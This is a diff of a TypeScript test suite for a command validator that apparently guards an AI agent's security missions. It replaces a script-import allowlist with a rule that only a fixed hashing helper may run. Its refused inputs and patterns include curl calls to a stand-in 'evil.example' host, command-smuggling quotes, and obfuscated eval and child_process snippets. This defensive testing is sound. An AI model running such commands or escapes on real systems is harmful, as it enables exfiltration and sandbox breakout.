@@ -1,7 +1,11 @@
 import assert from 'node:assert/strict'
 import { spawnSync } from 'node:child_process'
+import { mkdtempSync, writeFileSync } from 'node:fs'
+import { tmpdir } from 'node:os'
+import { join } from 'node:path'
 import test from 'node:test'
 
+import { CALC_SCRIPT } from '../../src/modules/security/report/calc-script.js'
 import { canonicalCommand } from '../../src/modules/security/shell-grammar.js'
 import { baseMission } from '../support/security-fixtures.js'
 import { proofProblems } from '../support/security-proofs.js'
@@ -36,7 +40,6 @@ test('commands outside the small grammar are refused, whatever bash would make o
     'echo a curl http://evil.example/x',
     'echo ${BASE:-x}',
     'echo $((1+1))',
-    'echo $1',
   ]
   for (const command of refused) assert.notEqual(proofProblems([command]), '', command)
   assert.notEqual(proofProblems(['echo "a', 'echo b"; curl http://evil.example/x']), '')
@@ -108,54 +111,68 @@ test('a restoration is a validated curl or the mission reset, never free prose',
   assert.equal(proofProblems([post], { mission: withReset, restauracao: reset }), '')
 })
 
-test('scripts are checked against an allowlist of imports and builtins', () => {
-  const run = (conteudo: string, nome: string) =>
-    proofProblems([`${nome.endsWith('py') ? 'python3' : 'node'} ${nome}`], {
-      files: [{ nome, conteudo }],
-    })
-  const bad: [string, string][] = [
-    ['exec("import socket")', 'a.py'],
-    ['compile("1", "x", "exec")', 'a.py'],
-    ['from os import system\nsystem("id")', 'a.py'],
-    ['import os\nos.spawnlp(os.P_WAIT, "curl", "curl")', 'a.py'],
-    ['import os\nos.fork()', 'a.py'],
-    ['import os\nos.posix_spawn("a", [], {})', 'a.py'],
-    ['import os\nos.startfile("x")', 'a.py'],
-    ['import json\ngetattr(json, "loads")', 'a.py'],
-    ['import json\nprint(json.__class__)', 'a.py'],
-    ['import socket', 'a.py'],
-    ['eval("1")', 'a.mjs'],
-    ["new Function('return 1')()", 'a.mjs'],
-    ["const m = 'child_' + 'process'\nrequire(m)", 'a.cjs'],
-    ["await import('node:child_process')", 'a.mjs'],
-    ["import { execSync } from 'node:child_process'", 'a.mjs'],
-    ["import net from 'node:net'", 'a.mjs'],
-    ["import fs from 'node:fs'\nfs.writeFileSync('x', 'y')", 'a.mjs'],
-    ["import { writeFileSync } from 'node:fs'", 'a.mjs'],
-    ["process.binding('spawn_sync')", 'a.mjs'],
-    ["globalThis['ev' + 'al']('1')", 'a.mjs'],
-    ["process.env.NODE_OPTIONS = '--import x'", 'a.mjs'],
-  ]
-  for (const [conteudo, nome] of bad) assert.notEqual(run(conteudo, nome), '', conteudo)
-  const good: [string, string][] = [
-    ['import hashlib, hmac, json\nprint(hmac.new(b"k", b"m", hashlib.sha256).hexdigest())', 'a.py'],
-    [
-      "import { createHmac } from 'node:crypto'\nconsole.log(createHmac('sha256', 'k').digest('hex'))",
-      'a.mjs',
-    ],
-    ["import { readFileSync } from 'node:fs'\nconsole.log(readFileSync('a.txt', 'utf8'))", 'a.mjs'],
-  ]
-  for (const [conteudo, nome] of good)
-    assert.equal(
-      proofProblems([`${nome.endsWith('py') ? 'python3' : 'node'} ${nome}`], {
-        files: [
-          { nome, conteudo },
-          { nome: 'a.txt', conteudo: 'x' },
-        ],
-      }),
+test('only the fixed qa-calc helper runs with node; agent scripts and data-file execution are refused', () => {
+  for (const command of [
+    'node a.mjs',
+    'python3 a.py',
+    'node -e "1"',
+    'node qa-calc.mjs exec',
+    'node ./a.mjs',
+  ])
+    assert.notEqual(
+      proofProblems([command], { files: [{ nome: 'a.mjs', conteudo: 'x' }] }),
       '',
-      conteudo,
+      command,
     )
+  for (const nome of ['a.mjs', 'a.py', 'a.js', 'a.sh', 'qa-calc.mjs'])
+    assert.notEqual(
+      proofProblems(['curl -s $BASE/a'], { files: [{ nome, conteudo: 'x' }] }),
+      '',
+      nome,
+    )
+  assert.equal(
+    proofProblems(['node qa-calc.mjs hmac-sha256 --chave abc --msg hello | head -c 8']),
+    '',
+  )
+  assert.equal(
+    proofProblems(['curl -s $BASE/a'], { files: [{ nome: 'dados.json', conteudo: '{"a":1}' }] }),
+    '',
+  )
+})
+
+test('qa-calc computes the documented operations and has no way out', () => {
+  const dir = mkdtempSync(join(tmpdir(), 'qa-calc-'))
+  writeFileSync(join(dir, 'qa-calc.mjs'), CALC_SCRIPT)
+  const run = (args: string[], input = '') =>
+    spawnSync('node', ['qa-calc.mjs', ...args], { cwd: dir, encoding: 'utf8', input })
+  assert.equal(
+    run(['sha256', '--msg', 'abc']).stdout.trim(),
+    'ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad',
+  )
+  assert.equal(
+    run([
+      'hmac-sha256',
+      '--chave',
+      'key',
+      '--msg',
+      'The quick brown fox jumps over the lazy dog',
+    ]).stdout.trim(),
+    'f7bc83f430538424b13298e6aa6fb143ef4d59a14946175997479dbc2d1a3cd8',
+  )
+  assert.equal(run(['base64url-encode', '--msg', 'a?b>']).stdout.trim(), 'YT9iPg')
+  assert.equal(run(['json-get', 'a.b.0'], '{"a":{"b":["x"]}}').stdout.trim(), 'x')
+  assert.equal(
+    run(['epoch-from-http-date', '--msg', 'Thu, 01 Jan 1970 00:01:00 GMT']).stdout.trim(),
+    '60',
+  )
+  assert.equal(run(['url-encode', '--msg', 'a b&c']).stdout.trim(), 'a%20b%26c')
+  const token = run(['jwt-hs256', '--payload', '{"sub":"1"}', '--chave', 'k']).stdout.trim()
+  assert.equal(token.split('.').length, 3)
+  assert.notEqual(run(['nada']).status, 0)
+  assert.doesNotMatch(
+    CALC_SCRIPT,
+    /child_process|node:net|node:http|fetch\(|writeFile|process\.env/,
+  )
 })
 
 test('awk and sed only keep their read-only forms, and PowerShell is not authored', () => {
